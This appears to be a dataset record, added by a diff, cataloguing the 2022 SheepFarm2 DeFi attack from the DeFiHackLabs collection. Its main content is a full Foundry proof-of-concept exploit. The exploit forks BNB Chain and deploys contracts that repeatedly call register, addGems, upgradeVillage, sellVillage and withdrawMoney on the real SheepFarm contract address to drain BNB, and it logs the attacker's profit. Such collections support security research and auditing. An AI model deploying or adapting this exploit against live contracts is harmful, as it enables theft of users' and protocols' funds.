@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20221101_sheepfarm2",
+  "slug": "sheepfarm2_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SheepFarm2",
+  "attack_date": "2022-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SheepFarm2 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Attack reason: Wrong function logic\n// Info about attack: https://twitter.com/BlockSecTeam/status/1592734292727455744\n// Tx: https://bscscan.com/tx/0x8b3e0e3ea04829f941ca24c85032c3b4aeb1f8b1b278262901c2c5847dc72f1c\n\ninterface ISheepFarm {\n    function register(\n        address neighbor\n    ) external;\n\n    function addGems() external payable;\n\n    function upgradeVillage(\n        uint256 farmId\n    ) external;\n\n    function sellVillage() external;\n\n    function withdrawMoney(\n        uint256 wool\n    ) external;\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 23_089_184);\n    }\n\n    function testExploit() public {\n        uint256 beforeBalance = address(this).balance;\n\n        for (uint256 i; i < 4; ++i) {\n            new AttackContract{value: 5e14}();\n        }\n\n        uint256 afterBalance = address(this).balance;\n\n        emit log_named_decimal_uint(\n            \"SheepFarm exploiter profit after attack (in BNB):\", afterBalance - beforeBalance, 18\n        );\n    }\n\n    receive() external payable {}\n}\n\ncontract AttackContract {\n    ISheepFarm public constant Farm = ISheepFarm(0x4726010da871f4b57b5031E3EA48Bde961F122aA);\n    address public constant neighbor = 0x14598f3a9f3042097486DC58C65780Daf3e3acFB;\n\n    constructor() payable {\n        for (uint256 i; i < 402; ++i) {\n            Farm.register(neighbor);\n        }\n\n        Farm.addGems{value: 5e14}();\n\n        for (uint256 i; i < 5; ++i) {\n            Farm.upgradeVillage(i);\n        }\n\n        Farm.sellVillage();\n\n        Farm.withdrawMoney(156_000);\n\n        selfdestruct(payable(msg.sender));\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-11/SheepFarm2_exp.sol",
+    "is_unlisted": true
+  }
+}
